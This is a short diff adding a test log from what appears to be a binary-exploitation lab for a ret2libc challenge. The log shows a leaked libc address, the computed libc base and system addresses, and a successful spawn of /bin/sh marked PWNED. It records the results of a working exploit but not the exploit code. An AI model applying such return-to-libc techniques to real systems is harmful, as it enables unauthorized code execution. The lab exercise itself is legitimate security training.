@@ -1,0 +1,21 @@
+
+==============================================================================
+== ret2libc3
+==============================================================================
+
+binary    : C:\lab2a\bin\ret2libc3
+rootfs    : C:\lab2a\env\rootfs1604
+events    : [('system', '/bin/sh', 2146684504, 2417355275)]
+checks    :
+  leaked __libc_start_main = 0x9001b540
+  computed libc base = 0x90003000
+  computed system@libc = 0x9003dda0
+  stage2 gets()/system() reached: True
+  marker in output: True
+
+No surprise anymore, system disappeard QQ.
+Can you find it !?@��`3���Ƅ
+No surprise anymore, system disappeard QQ.
+Can you find it !?/bin/sh: 0: can't access tty; job control turned off
+$ PWNED_ret2libc3
+
